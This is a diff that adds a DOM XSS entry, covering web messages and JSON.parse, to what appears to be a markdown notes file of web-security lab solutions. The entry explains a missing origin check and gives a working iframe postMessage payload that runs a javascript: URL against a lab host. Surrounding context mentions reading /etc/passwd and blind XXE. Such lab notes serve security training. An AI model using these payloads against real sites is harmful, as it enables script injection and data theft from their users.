@@ -141,6 +141,17 @@ filename=/etc/passwd
 
 ---
 
+### DOM XSS using web messages and JSON.parse
+
+**Methodology:** The web message is `JSON.parse()`d; the `load-channel` case sets an iframe `src` from the message's `url` property, with no origin check. Send a JSON web message whose `url` is a `javascript:` payload.
+
+**Payload(s):**
+```
+<iframe src=https://YOUR-LAB-ID.web-security-academy.net/ onload='this.contentWindow.postMessage("{\"type\":\"load-channel\",\"url\":\"javascript:print()\"}","*")'>
+```
+
+---
+
 ## XXE injection
 
 ### Blind XXE with out-of-band interaction via XML parameter entities
